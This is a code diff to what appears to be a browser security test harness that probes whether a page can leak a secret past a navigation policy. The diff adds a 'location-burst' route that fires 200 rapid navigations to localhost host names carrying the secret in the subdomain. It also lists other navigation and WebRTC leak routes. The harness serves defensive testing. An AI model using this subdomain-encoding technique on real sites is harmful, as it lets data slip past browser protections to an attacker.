@@ -27,7 +27,7 @@ export async function startCanary() {
 
 /** Routes that replace the page, so each needs a page load of its own. All others run together. */
 export const LEAVING_ROUTES = [
-  "form", "parent", "top", "meta-refresh", "open-self", "link-self", "link-ping", "link-download", "replace", "location", "blob-self", "data-self",
+  "form", "parent", "top", "meta-refresh", "open-self", "link-self", "link-ping", "link-download", "replace", "location", "location-burst", "blob-self", "data-self",
   "webrtc-javascript-self", "webrtc-javascript-link", "webrtc-javascript-open", "webrtc-write", "webrtc-write-split",
 ];
 
@@ -159,6 +159,11 @@ function attack({ http, stun, leaving, route: fixed }) {
       "link-self": () => add("a", { href: to("link-self") }, document.body).click(),
       replace: () => location.replace(to("replace")),
       location: () => { location.href = to("location"); },
+      // Chromium connects before the policy stops a navigation. Each new host name could carry more of the row.
+      "location-burst": () => {
+        let left = 200;
+        const timer = setInterval(() => { if (left-- > 0) location.href = `http://${secret}-${left}.localhost:${http.split(":")[1]}/location-burst`; else clearInterval(timer); }, 1);
+      },
       "blob-self": () => { location.href = URL.createObjectURL(new Blob([`<script>location.href = "${to("blob-self")}"` + end], { type: "text/html" })); },
       "data-self": () => { location.href = "data:text/html," + encodeURIComponent(`<script>location.href = "${to("data-self")}"` + end); },
     };
